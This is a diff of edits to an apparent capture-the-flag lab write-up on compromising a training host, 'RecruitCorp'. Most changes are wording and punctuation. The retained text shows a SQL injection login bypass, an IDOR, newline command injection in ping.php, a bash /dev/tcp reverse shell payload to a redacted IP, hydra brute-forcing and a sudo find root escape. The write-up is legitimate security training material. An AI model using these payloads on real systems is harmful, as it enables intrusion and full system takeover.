@@ -8,13 +8,13 @@ First stop was just the site itself in the browser.
 
 ![The RecruitCorp careers portal homepage with a Spring 2026 Hiring Drive notice and open roles.](./img/opspromo-recon-homepage.png)
 
-Nothing useful in the page content and nothing in the page source — just marketing copy, a list of open roles, and a `careers@recruitcorp.thm` contact address. The contact address looked like it might be worth following up on, but it didn't lead anywhere further; the real leads came from scanning the host.
+Nothing useful in the page content and nothing in the page source—just marketing copy, a list of open roles, and a `careers@recruitcorp.thm` contact address. The contact address looked like it might be worth following up on, but it didn't lead anywhere further; the real leads came from scanning the host.
 
 A quick look with Wappalyzer confirmed the stack before digging further:
 
 ![Wappalyzer showing Apache HTTP Server 2.4.58, PHP and Ubuntu.](./img/opspromo-recon-wappalyzer.png)
 
-Apache 2.4.58, PHP, Ubuntu — nothing exotic.
+Apache 2.4.58, PHP, Ubuntu—nothing exotic.
 
 ### Port Scan
 
@@ -112,7 +112,7 @@ This share is reserved for future internal file distribution.
 Nothing to see here yet.
 ```
 
-A dead end — the README only says the share is reserved for future use, nothing on it yet. Back to the web app.
+The README only says the share is reserved for future use, nothing on it yet. Back to the web app.
 
 ## Web Enumeration
 
@@ -152,7 +152,7 @@ admin                   [Status: 301, Size: 316, Words: 20, Lines: 10, Duration:
 [INFO] Adding a new job to the queue: http://10.114.148.251/admin/FUZZ
 ```
 
-It confirmed `/admin/` and nothing beyond it that mattered — the rest of the work came from the admin portal itself.
+It confirmed `/admin/` and nothing beyond it that mattered. 
 
 ## Admin Panel — SQL Injection Login Bypass
 
@@ -164,11 +164,11 @@ Tried the form with throwaway credentials first, watching the request in the net
 
 ![Firefox network tab showing the POST form data with username and password fields.](./img/opspromo-sqli-network-form-data.png)
 
-Plain form POST, `username` and `password` fields, nothing unusual in the headers — worth trying a classic SQL injection on the username field before anything heavier. 
+Plain form POST, `username` and `password` fields, nothing unusual in the headers. Decided to try a simple SQL injection on the username field before anything heavier. 
 
 ![The admin sign-in form with the username admin'-- after a failed attempt showing Invalid credentials.](./img/opspromo-sqli-username-payload.png)
 
-And that simple injection got straight past the check, landing on the admin dashboard logged in as `admin`:
+Which got straight past the check, landing on the admin dashboard logged in as `admin`:
 
 ![The RecruitCorp admin dashboard after the login bypass, logged in as admin.](./img/opspromo-sqli-admin-dashboard.png)
 
@@ -180,7 +180,7 @@ The dashboard's "View own profile" link led here:
 http://10.114.148.251/admin/users/lookup.php?id=1
 ```
 
-An `id` parameter on the URL is always worth poking at — tried IDOR before assuming it might be some kind of file-path/LFI issue, and IDOR it was: incrementing the `id` just returned other users' records with no authorisation check.
+An `id` parameter on the URL is always worth poking at. Tried IDOR, and IDOR it was: incrementing the `id` just returned other users' records with no authorisation check.
 
 ![User lookup page for ID 1, the admin account.](./img/opspromo-idor-lookup-id1.png)
 
@@ -190,7 +190,7 @@ Profiles existed up to ID 9 and nothing past that, but ID 7 was the interesting 
 
 ![User lookup page for ID 7, a sysmaint service account whose notes point to ping.php.](./img/opspromo-idor-lookup-id7.png)
 
-A service account with its notes field pointing straight at an internal path — worth following up directly.
+A service account with its notes field pointing straight at an internal path, which I followed up on directly.
 
 ## Command Injection in `ping.php`
 
@@ -200,15 +200,7 @@ http://10.114.148.251/admin/sysmaint-checks/ping.php
 
 ![The ping.php page showing its usage message with the host parameter.](./img/opspromo-cmdi-ping-usage.png)
 
-It very helpfully told me exactly what parameter it wanted. First attempt just tried to inject a command directly in place of a host value:
-
-```
-http://10.114.148.251/admin/sysmaint-checks/ping.php?host=cat+ping.php
-```
-
-![ping failing to resolve ping.php as a hostname when cat is injected directly.](./img/opspromo-cmdi-ping-direct-cat.png)
-
-That came back as `ping` itself trying (and failing) to resolve `ping.php` as a hostname, rather than `cat` running as a separate command — so whatever was happening with the input, it was still landing inside a single `ping` invocation rather than breaking out of it. My guess was the `host` value might get checked for something resembling a valid target first, so I gave it a real IP up front and tried stacking a second command after a URL-encoded newline (`%0A`), on the assumption that newlines weren't being filtered:
+It very helpfully told me exactly what parameter it wanted. I gave it a real IP up front and tried stacking a second command after a URL-encoded newline (`%0A`):
 
 ```
 http://10.114.148.251/admin/sysmaint-checks/ping.php?host=127.0.0.1%0Acat+ping.php
@@ -216,7 +208,7 @@ http://10.114.148.251/admin/sysmaint-checks/ping.php?host=127.0.0.1%0Acat+ping.p
 
 ![Ping output followed by the PHP source of ping.php, revealing the shell_exec call.](./img/opspromo-cmdi-ping-newline-source.png)
 
-That confirmed it outright: the `host` parameter goes straight into `shell_exec` with no sanitisation.
+This confirmed that the `host` parameter goes unsanitised into `shell_exec`.
 
 ## Gaining a Shell
 
@@ -249,7 +241,7 @@ usage: nc [-46CDdFhklNnrStUuvZz] [-I length] [-i interval] [-M ttl]
 	  [destination] [port]
 ```
 
-`-e` got rejected outright. My first thought was that the plain `-e` flag wasn't surviving the request — maybe the dash itself needed URL-encoding (`%2D`), so I tried a variant with that too, but to no avail. I ultimately checked the target's `nc -h` to see what was actually available:
+`-e` got rejected outright. My first thought was that the plain `-e` flag wasn't surviving the request—maybe the dash itself needed URL-encoding (`%2D`)—so I tried a variant with that too, but to no avail. I ultimately checked the target's `nc -h` to see what was actually available:
 
 ```
 http://10.114.148.251/admin/sysmaint-checks/ping.php?host=127.0.0.1%0Anc+-h
@@ -307,7 +299,7 @@ usage: nc [-46CDdFhklNnrStUuvZz] [-I length] [-i interval] [-M ttl]
 	Port numbers can be individual or ranges: lo-hi [inclusive]
 ```
 
-That settled it — this is the OpenBSD build of netcat (confirmed by the banner line), which doesn't ship an `-e` option at all, so no amount of encoding the dash would have helped. Switched to a bash `/dev/tcp` reverse shell instead, after confirming bash was present:
+That settled it: this is the OpenBSD build of netcat (confirmed by the banner line), which doesn't ship an `-e` option at all, so no amount of encoding the dash would have helped. Switched to a bash `/dev/tcp` reverse shell instead, after confirming bash was present:
 
 ```
 http://10.114.148.251/admin/sysmaint-checks/ping.php?host=127.0.0.1%0Awhich+/bin/bash
@@ -329,7 +321,7 @@ Built the payload:
 bash -c 'bash -i >& /dev/tcp/—REDACTED—/1234 0>&1'
 ```
 
-Url-encoded it:
+URL-encoded it:
 
 ```
 bash%20-c%20%27bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F—REDACTED—%2F1234%200%3E%261%27
@@ -424,7 +416,7 @@ www-data@recruitcorp:/var/www/html/admin/users$ find / -group jford 2>/dev/null
 /home/jford
 ```
 
-Nothing beyond the home directory itself, no crontab, and `sudo -l` as `www-data` asked for a password I didn't have — a dead end from this account.
+Nothing beyond the home directory itself, no crontab, and `sudo -l` as `www-data` asked for a password I didn't have—a dead end from this account.
 
 The site's own front page had mentioned a "Spring 2026 Hiring Drive", which looked like a plausible seed for a password, so built a mutated wordlist from it:
 
@@ -452,7 +444,7 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-20 23:03:
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-20 23:03:49
 ```
 
-Credentials found: `jford:—REDACTED—` Logged in and found `user.txt` immediately
+Credentials found: `jford:—REDACTED—`. Logged in and found `user.txt` immediately.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -480,7 +472,7 @@ User jford may run the following commands on recruitcorp:
     (root) NOPASSWD: /usr/bin/find
 ```
 
-`find` with NOPASSWD — checked GTFOBins for the known abuse of that:
+`find` with NOPASSWD. Checked GTFOBins for the known abuse of that:
 
 ![The GTFOBins entry for find showing the sudo shell escape.](./img/opspromo-privesc-gtfobins-find.png)
 
@@ -502,6 +494,6 @@ flag.txt  snap
 —REDACTED—
 ```
 
-### Question —What is the content of flag.txt?
+### Question — What is the content of flag.txt?
 
 **Answer:** `—REDACTED—`
